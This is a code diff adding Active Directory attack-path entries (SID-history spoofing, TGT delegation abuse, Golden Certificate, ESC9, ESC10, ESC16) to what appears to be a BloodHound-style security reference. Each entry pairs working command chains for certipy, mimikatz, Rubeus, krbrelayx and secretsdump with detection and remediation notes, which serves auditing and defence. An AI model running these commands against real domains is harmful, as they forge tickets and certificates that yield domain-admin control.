@@ -736,6 +736,81 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '${stripDom
     references: ["MITRE ATT&CK T1484.002"]
   },
 
+  SpoofSIDHistory: {
+    category: "Domain Trust",
+    mitre: "T1134.005 (SID-History Injection)",
+    summary: "The trusting domain does not filter SIDs from this partner (external trust without quarantine, or a forest trust with TREAT_AS_EXTERNAL). Whoever controls the partner forges a ticket whose SID history carries a privileged SID of the trusting domain (RID 1000 or above across a forest trust).",
+    linuxAbuse: ({ dom }) =>
+      `ticketer.py -domain ${dom} -aesKey <krbtgt_aes> -extra-sid <target_domain_sid>-<rid_ge_1000> <user>`,
+    windowsAbuse: () =>
+      `kerberos::golden /user:<user> /domain:<src_domain> /sid:<src_sid> /krbtgt:<trust_or_krbtgt> /sids:<target_sid>-<rid_ge_1000> /ptt`,
+    opsec: "Cross-trust TGS requests carrying injected SID history values (Event ID 4769 on the trusting DC).",
+    remediation: "Enable SID filtering (netdom trust /quarantine:yes for external trusts) and clear TREAT_AS_EXTERNAL / SID history on forest trusts (netdom trust /enablesidhistory:no).",
+    references: ["MITRE ATT&CK T1134.005", "BloodHound edge: SpoofSIDHistory"]
+  },
+
+  AbuseTGTDelegation: {
+    category: "Domain Trust",
+    mitre: "T1558 (Steal or Forge Kerberos Tickets)",
+    summary: "The partner trusts this domain and the trust allows TGT delegation (0x800). Whoever controls the partner coerces a DC of this domain to authenticate to an unconstrained-delegation host in the partner and keeps the DC's TGT.",
+    linuxAbuse: () =>
+      `krbrelayx.py --krbsalt <PARTNER.DOMAIN>host<host> --krbpass <machine_pass>\ncoercer coerce -t <dc_fqdn> -l <unconstrained_host_in_partner>\nsecretsdump.py -k -no-pass <dc_fqdn>`,
+    windowsAbuse: () =>
+      `Rubeus.exe monitor /interval:5 /nowrap\nSpoolSample.exe <dc_fqdn> <unconstrained_host>\nRubeus.exe ptt /ticket:<dc_tgt>`,
+    opsec: "Coercion RPC calls to the DC (MS-RPRN / MS-EFSR) and a DC TGT used from a host in another forest.",
+    remediation: "Disable TGT delegation across the trust (netdom trust <trusting> /domain:<trusted> /EnableTGTDelegation:No) and put Tier-0 accounts in Protected Users.",
+    references: ["Microsoft KB4490425", "BloodHound edge: AbuseTGTDelegation"]
+  },
+
+  GoldenCert: {
+    category: "ADCS",
+    mitre: "T1649 (Steal or Forge Authentication Certificates)",
+    summary: "This computer hosts an Enterprise CA. Local admin on it can back up the CA's private key and forge a certificate for any account, which authenticates as that account until the CA certificate expires.",
+    linuxAbuse: ({ dom }) =>
+      `certipy ca -backup -ca '<CA name>' -u '<admin>@${dom}' -p '<pass>' -target <ca_host>\ncertipy forge -ca-pfx '<CA name>.pfx' -upn administrator@${dom}\ncertipy auth -pfx administrator_forged.pfx`,
+    windowsAbuse: () =>
+      `SharpDPAPI.exe certificates /machine\nForgeCert.exe --CaCertPath ca.pfx --CaCertPassword <pw> --Subject CN=User --SubjectAltName administrator@<domain> --NewCertPath admin.pfx --NewCertPassword <pw>`,
+    opsec: "No CA issuance event is logged for a forged certificate; watch for CA key backup and PKINIT logons with certificates the CA never issued.",
+    remediation: "Treat CA servers as Tier-0: only Tier-0 admins may log on, and protect the CA key with an HSM.",
+    references: ["SpecterOps Certified Pre-Owned: DPERSIST1", "BloodHound edge: GoldenCert"]
+  },
+
+  ESC9: {
+    category: "ADCS",
+    mitre: "T1649 (No Security Extension - ESC9)",
+    summary: "The source holds GenericAll or GenericWrite over an account that can enroll in a template with CT_FLAG_NO_SECURITY_EXTENSION, and a DC is not in Full Enforcement. Setting that account's UPN to a Tier-0 name yields a certificate the DC maps to the Tier-0 account.",
+    linuxAbuse: ({ dom }) =>
+      `certipy shadow auto -u '<attacker>@${dom}' -p '<pass>' -account <victim>\ncertipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template <template>\ncertipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn <victim>@${dom}\ncertipy auth -pfx administrator.pfx -domain ${dom}`,
+    windowsAbuse: () => `Whisker.exe add /target:<victim>\nSet-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:<template>`,
+    opsec: "UPN changes on the victim (Event ID 4738) followed by an issuance (4887) and a PKINIT logon (4768) as another account.",
+    remediation: "Set StrongCertificateBindingEnforcement=2 on every DC, remove CT_FLAG_NO_SECURITY_EXTENSION, and remove the write right over the victim.",
+    references: ["Certipy 4.0: ESC9 and ESC10", "MITRE ATT&CK T1649"]
+  },
+
+  ESC10: {
+    category: "ADCS",
+    mitre: "T1649 (Weak Certificate Mapping - ESC10)",
+    summary: "A DC maps certificates by UPN without a strong binding (StrongCertificateBindingEnforcement=0, or the Schannel UPN mapping bit). Write access over any account that can enroll in a client-auth template becomes a certificate for a Tier-0 account.",
+    linuxAbuse: ({ dom }) =>
+      `certipy shadow auto -u '<attacker>@${dom}' -p '<pass>' -account <victim>\ncertipy account update -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template User\ncertipy auth -pfx administrator.pfx`,
+    windowsAbuse: () => `Whisker.exe add /target:<victim>\nSet-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:User`,
+    opsec: "UPN changes on the victim (4738), then a certificate logon for a different account.",
+    remediation: "Set StrongCertificateBindingEnforcement=2 and clear the UPN bit (0x4) from Schannel CertificateMappingMethods on every DC.",
+    references: ["Certipy 4.0: ESC9 and ESC10", "Microsoft KB5014754"]
+  },
+
+  ESC16: {
+    category: "ADCS",
+    mitre: "T1649 (CA-wide Missing SID Extension - ESC16)",
+    summary: "The CA leaves the SID security extension out of every certificate (DisableExtensionList) and a DC is not in Full Enforcement, so every client-auth template behaves like ESC9 for an attacker with write access over an account that can enroll.",
+    linuxAbuse: ({ dom }) =>
+      `certipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template User\ncertipy auth -pfx administrator.pfx`,
+    windowsAbuse: () => `Set-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:User`,
+    opsec: "Issuance without szOID_NTDS_CA_SECURITY_EXT and a certificate logon for a different account.",
+    remediation: "Remove 1.3.6.1.4.1.311.25.2 from the CA's DisableExtensionList and set StrongCertificateBindingEnforcement=2 on every DC.",
+    references: ["Certipy 5: ESC16", "Microsoft KB5014754"]
+  },
+
   CrossForestTrust: {
     category: "Domain Trust",
     mitre: "T1484.002 (Cross-Forest SID Filtering Bypass)",
